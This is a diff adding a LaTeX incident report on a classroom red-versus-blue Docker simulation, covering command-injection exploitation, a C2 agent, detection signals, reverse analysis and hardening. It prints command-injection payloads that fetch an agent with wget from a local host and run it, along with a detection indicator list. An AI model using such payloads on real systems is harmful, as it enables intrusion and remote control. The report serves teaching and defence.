@@ -1,0 +1,351 @@
+\documentclass[11pt]{report}
+\usepackage[margin=1in]{geometry}
+\usepackage[T1]{fontenc}
+\usepackage[utf8]{inputenc}
+\usepackage{lmodern}
+\usepackage{hyperref}
+\usepackage{booktabs}
+\usepackage{longtable}
+\usepackage{array}
+\usepackage{enumitem}
+\usepackage{listings}
+\usepackage{xcolor}
+\usepackage{setspace}
+\usepackage{titlesec}
+
+\hypersetup{
+  colorlinks=true,
+  linkcolor=blue,
+  urlcolor=blue,
+  pdftitle={Incident Report: Red vs Blue Malware Drop and Detection Simulation}
+}
+
+\lstdefinestyle{reportstyle}{
+  basicstyle=\ttfamily\small,
+  breaklines=true,
+  frame=single,
+  backgroundcolor=\color[gray]{0.97},
+  columns=fullflexible
+}
+\lstset{style=reportstyle}
+
+\titleformat{\chapter}[hang]{\bfseries\Large}{\thechapter.}{0.75em}{}
+
+\title{Incident Report: Red vs Blue Malware Drop and Detection Simulation}
+\author{Prepared for Class Presentation}
+\date{April 20, 2026}
+
+\begin{document}
+\onehalfspacing
+
+\maketitle
+\tableofcontents
+\clearpage
+
+\chapter*{Executive Summary}
+\addcontentsline{toc}{chapter}{Executive Summary}
+This report documents a controlled classroom security incident simulation conducted in a local Docker environment. The exercise modeled a full attack-defend-analyze cycle:
+\begin{enumerate}[label=\arabic*.]
+  \item Blue Team exposed a deliberately vulnerable Flask service.
+  \item Red Team performed reconnaissance and exploited command injection to drop and execute an agent.
+  \item Blue Team captured telemetry and generated detections from HTTP, process, and network data.
+  \item The payload was reverse analyzed to recover encoded configuration and execution behavior.
+\end{enumerate}
+
+The final validated run demonstrated complete end-to-end coverage with the following confirmed outcomes:
+\begin{itemize}
+  \item Successful exploitation and payload execution.
+  \item Successful C2 beaconing and command-result exchange.
+  \item Successful Blue-side alert generation across multiple detection signals.
+  \item Successful reverse-engineering decode of base64 and XOR-obfuscated values.
+\end{itemize}
+
+\chapter{Incident Context and Scope}
+
+\section{Objective}
+The objective was to create a reproducible incident scenario suitable for classroom presentation and technical discussion. The scenario was intentionally scoped to a single host using Docker and local services.
+
+\section{Environment}
+\begin{itemize}
+  \item Host OS: Windows
+  \item Container Runtime: Docker Desktop with Linux context
+  \item Target Service: Flask application in container \texttt{blue-service}
+  \item Red Infrastructure: Host-side C2 server and HTTP file server
+  \item Analysis Tooling: Python scripts and JSONL log artifacts
+\end{itemize}
+
+\section{Safety Boundaries}
+\begin{itemize}
+  \item Simulation restricted to local, controlled assets.
+  \item No external target interaction.
+  \item Agent command execution constrained by allowlisted command set.
+  \item Artifacts retained only for educational forensics and reporting.
+\end{itemize}
+
+\chapter{System Architecture}
+
+\section{Logical Flow}
+\begin{lstlisting}
+[Red Operator Terminal (WSL)]
+        | exploit.sh (recon + payload delivery)
+        v
+[Blue Docker Service :5000]
+        | /ping command injection
+        | /debug/read unauthenticated file read
+        v
+[/tmp/agent.py running in container]
+        | beacon + result exchange over TCP
+        v
+[Host C2 Server :9001]
+
+Parallel Blue Telemetry:
+- http_events.jsonl
+- process_events.jsonl
+- network_events.jsonl
+- alerts.jsonl
+\end{lstlisting}
+
+\section{Component Responsibilities}
+\begin{longtable}{p{0.22\textwidth}p{0.72\textwidth}}
+\toprule
+Component & Responsibility \\
+\midrule
+\texttt{blue-team/app.py} & Exposes vulnerable routes and records HTTP telemetry before request handling. \\
+\texttt{blue-team/logger.py} & Captures process baseline, new process events, and new TCP connection events. \\
+\texttt{blue-team/detector.py} & Applies heuristic rules and writes alert records to \texttt{alerts.jsonl}. \\
+\texttt{blue-team/start.sh} & Starts detector in background and launches Flask app reliably at container boot. \\
+\texttt{red-team/exploit.sh} & Performs recon, payload drop, payload execution, and quick verification. \\
+\texttt{red-team/agent.py} & Simulated agent with supervisor-worker model, beacon loop, and command execution. \\
+\texttt{red-team/c2_server.py} & Accepts agent connections, issues task plan, and logs all interactions. \\
+\texttt{re-analysis/decode_agent.py} & Decodes embedded base64 tokens and XOR-encoded marker values. \\
+\bottomrule
+\end{longtable}
+
+\chapter{Incident Timeline}
+
+\section{Relative Timeline}
+\begin{longtable}{p{0.15\textwidth}p{0.75\textwidth}}
+\toprule
+Time & Event \\
+\midrule
+T+00:00 & Blue container deployed; service health check returned healthy. \\
+T+00:30 & Detector process confirmed running in container. \\
+T+01:00 & Host-side C2 and HTTP servers started. \\
+T+01:30 & Red recon executed with \texttt{nmap} on target port 5000. \\
+T+02:00 & Command injection used to fetch \texttt{/tmp/agent.py} via \texttt{wget}. \\
+T+02:10 & Command injection used to execute \texttt{python3 /tmp/agent.py}. \\
+T+02:20 & C2 received beacon and task results (for example \texttt{whoami}). \\
+T+02:30 & Blue logs and alerts captured suspicious query, process spawn, and egress signals. \\
+T+03:00 & Reverse-analysis decode script recovered encoded values and team marker. \\
+\bottomrule
+\end{longtable}
+
+\chapter{Technical Attack Narrative}
+
+\section{Initial Access}
+The attack path relied on intentional command injection in \texttt{/ping}. User input from the \texttt{host} query parameter was directly appended to a shell command and executed with \texttt{shell=True}.
+
+\section{Payload Delivery}
+The exploit script delivered the payload through the vulnerable endpoint:
+\begin{lstlisting}
+/ping?host=127.0.0.1;wget http://host.docker.internal:8000/agent.py -O /tmp/agent.py
+\end{lstlisting}
+
+\section{Execution}
+The payload was launched through a second injected command:
+\begin{lstlisting}
+/ping?host=127.0.0.1;python3 /tmp/agent.py --c2-host host.docker.internal --c2-port 9001 ...
+\end{lstlisting}
+
+\section{Command and Control}
+The running worker process established TCP connectivity to the C2 listener and exchanged newline-delimited JSON messages:
+\begin{itemize}
+  \item \texttt{type=beacon} messages from agent to C2.
+  \item \texttt{type=task} messages from C2 to agent.
+  \item \texttt{type=result} messages from agent to C2.
+\end{itemize}
+
+\chapter{Detection and Forensic Evidence}
+
+\section{Blue Telemetry Sources}
+\begin{itemize}
+  \item \texttt{artifacts/blue-logs/http\_events.jsonl}
+  \item \texttt{artifacts/blue-logs/process\_events.jsonl}
+  \item \texttt{artifacts/blue-logs/network\_events.jsonl}
+  \item \texttt{artifacts/blue-logs/alerts.jsonl}
+\end{itemize}
+
+\section{Observed Evidence From Validated Run}
+\begin{longtable}{p{0.38\textwidth}p{0.18\textwidth}p{0.34\textwidth}}
+\toprule
+Artifact & Observed Count & Notes \\
+\midrule
+\texttt{http\_events.jsonl} & 13 lines & Includes recon, exploit, and debug-read requests. \\
+\texttt{process\_events.jsonl} & 3 lines & Baseline plus new \texttt{python3} process events. \\
+\texttt{network\_events.jsonl} & 5 lines & Includes C2 connection on remote port 9001. \\
+\texttt{alerts.jsonl} & 10 lines & Contains multi-signal detections. \\
+\texttt{c2\_events.jsonl} & 37 lines & Contains beacon and result sequence. \\
+\bottomrule
+\end{longtable}
+
+\section{Alert Signal Coverage}
+Alerts produced by detector logic included:
+\begin{itemize}
+  \item \texttt{http\_suspicious\_ping\_query}
+  \item \texttt{filesystem\_new\_tmp\_python}
+  \item \texttt{process\_suspicious\_spawn}
+  \item \texttt{network\_unexpected\_egress}
+\end{itemize}
+
+\section{Representative Indicator Set}
+\begin{itemize}
+  \item Suspicious HTTP query markers: \texttt{;}, \texttt{wget}, \texttt{python3}, \texttt{/tmp/}
+  \item Dropped artifact path: \texttt{/tmp/agent.py}
+  \item Unexpected process names: \texttt{python3} with \texttt{agent.py} command line
+  \item Unexpected egress destination: host bridge endpoint on port \texttt{9001}
+\end{itemize}
+
+\chapter{Reverse Engineering Mechanics Used}
+
+\section{Purpose}
+The reverse-engineering phase reconstructed attacker intent from the payload source and runtime behavior. Obfuscation was intentionally lightweight to keep the exercise teachable in one session.
+
+\section{Mechanic 1: Static String Triage}
+The first step was static inspection for encoded blobs and command vocabulary. This identifies likely configuration values and command catalogs before full control-flow analysis.
+
+\section{Mechanic 2: Base64 Extraction and Decode}
+\texttt{decode\_agent.py} scans the source with a base64 token regex and attempts printable decode.
+
+Recovered values included:
+\begin{itemize}
+  \item Encoded C2 default host: decoded to \texttt{127.0.0.1}
+  \item Encoded command catalog: decoded to \texttt{whoami,id,uname -a,hostname,ps\_top,net\_summary,sleep\_short}
+\end{itemize}
+
+\section{Mechanic 3: XOR Marker Reconstruction}
+The agent stores a list of integers and a single-byte XOR key. The decoded label is reconstructed by:
+\begin{lstlisting}
+decoded_char = encoded_value XOR key
+\end{lstlisting}
+
+In this incident, key \texttt{23} decoded the marker to \texttt{redbluelab}.
+
+\section{Mechanic 4: Control-Flow Recovery}
+Behavior was reconstructed by identifying two execution modes:
+\begin{itemize}
+  \item Supervisor mode: launches and restarts worker process.
+  \item Worker mode: beacon loop, command receive, command execution, result send.
+\end{itemize}
+
+This clarified persistence simulation and runtime responsibilities.
+
+\section{Mechanic 5: Protocol Inference}
+The C2 channel uses newline-delimited JSON over TCP. Message types were inferred from logs and code:
+\begin{itemize}
+  \item Agent to C2: beacon and result payloads.
+  \item C2 to agent: task payload containing allowlisted command.
+\end{itemize}
+
+\section{Mechanic 6: Dynamic Correlation}
+Static findings were validated dynamically against runtime logs:
+\begin{itemize}
+  \item Process telemetry confirmed worker process creation.
+  \item Network telemetry confirmed connection to C2 endpoint.
+  \item C2 logs confirmed command execution results (for example \texttt{whoami -> root}).
+\end{itemize}
+
+\chapter{Root Cause Analysis}
+
+\section{Primary Root Causes}
+\begin{enumerate}[label=\arabic*.]
+  \item Unsanitized shell execution in \texttt{/ping} endpoint.
+  \item Unauthenticated debug route enabling arbitrary file reads.
+  \item Container execution as root, amplifying process visibility and impact of exploit path.
+\end{enumerate}
+
+\section{Contributing Factors}
+\begin{itemize}
+  \item Intentional insecure design for educational realism.
+  \item Initially inconsistent detector startup path during early testing.
+\end{itemize}
+
+\chapter{Containment, Eradication, and Recovery Actions}
+
+\section{Containment During Simulation}
+\begin{itemize}
+  \item Isolated execution in local Docker environment.
+  \item Local-only C2 and payload hosting.
+  \item Controlled command allowlist in agent and C2 flow.
+\end{itemize}
+
+\section{Reliability and Quality Fixes Applied}
+\begin{itemize}
+  \item Added \texttt{wget} in Blue image to match exploit delivery path.
+  \item Added \texttt{blue-team/start.sh} and updated container command for detector auto-start.
+  \item Standardized absolute log redirection paths for PowerShell process launch.
+\end{itemize}
+
+\section{Recovery}
+\begin{itemize}
+  \item Teardown performed via \texttt{docker compose down --remove-orphans}.
+  \item Host-side background processes and listeners terminated.
+  \item Artifacts retained for presentation and evidence review.
+\end{itemize}
+
+\chapter{Recommendations and Hardening Plan}
+
+\section{Immediate Fixes}
+\begin{itemize}
+  \item Replace shell-based ping invocation with validated argument handling.
+  \item Remove or secure debug file-read route behind strong authentication/authorization.
+  \item Run service as non-root and apply least privilege controls.
+\end{itemize}
+
+\section{Detection Improvements}
+\begin{itemize}
+  \item Add rule tuning to reduce expected false positives from recon traffic.
+  \item Introduce egress policy checks by default, not only anomaly detection.
+  \item Add unit/integration tests for each alert signal path.
+\end{itemize}
+
+\section{Operational Improvements}
+\begin{itemize}
+  \item Keep absolute paths for Windows process redirection in runbooks.
+  \item Add one-command smoke test script for pre-demo verification.
+  \item Track incident run metadata in a timestamped report appendix.
+\end{itemize}
+
+\chapter{Appendix A: Key Commands Used}
+
+\section{Deploy and Health}
+\begin{lstlisting}
+docker compose up --build -d
+curl http://127.0.0.1:5000/healthz
+\end{lstlisting}
+
+\section{Red Infrastructure}
+\begin{lstlisting}
+python red-team/c2_server.py --host 0.0.0.0 --port 9001 --log-dir artifacts/c2-logs
+cd red-team
+python -m http.server 8000
+\end{lstlisting}
+
+\section{Exploit Execution}
+\begin{lstlisting}
+cd red-team
+bash exploit.sh
+\end{lstlisting}
+
+\section{Reverse Analysis}
+\begin{lstlisting}
+python re-analysis/decode_agent.py --agent-path red-team/agent.py
+\end{lstlisting}
+
+\chapter{Appendix B: Build Instructions for This Report}
+From repository root:
+\begin{lstlisting}
+pdflatex INCIDENT_REPORT.tex
+\end{lstlisting}
+Run twice if table-of-contents references need refresh.
+
+\end{document}
